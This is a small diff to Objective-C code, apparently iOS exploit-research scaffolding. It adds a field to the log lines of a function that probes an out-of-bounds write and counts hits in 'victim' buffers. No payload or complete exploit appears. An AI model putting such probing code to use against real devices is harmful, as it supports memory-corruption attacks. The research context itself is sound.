@@ -207,8 +207,9 @@ void ProbeF1OOB(void) {
                 if (p[j] == val) { hits++; break; }
             }
         }
-        [[ProbeLog shared] log:@"F1OOB: idx=0x%x val=0x%x status=%ld victim_hits=%d",
-            idx * 4, val, (long)cb.status, hits];
+        [[ProbeLog shared] log:@"F1OOB: idx=0x%x val=0x%x status=%ld victim_hits=%d self=0x%x",
+            idx * 4, val, (long)cb.status, hits,
+            (base && idx < 0x40000) ? ((uint32_t *)base)[idx] : 0];
     }
 
     if (@available(iOS 16.0, *)) {
@@ -235,8 +236,9 @@ void ProbeF1OOB(void) {
             for (int j = 0; j < 0x4000 / 4; j++) {
                 if (p[j] == val) { hits++; break; }
             }
-            [[ProbeLog shared] log:@"F1OOB target: victim=%d delta=0x%llx idx=0x%x status=%ld hits=%d",
-                i, (unsigned long long)delta, idx * 4, (long)cb.status, hits];
+            [[ProbeLog shared] log:@"F1OOB target: victim=%d delta=0x%llx idx=0x%x status=%ld hits=%d self=0x%x",
+                i, (unsigned long long)delta, idx * 4, (long)cb.status, hits,
+                (base && idx < 0x40000) ? ((uint32_t *)base)[idx] : 0];
         }
     }
 
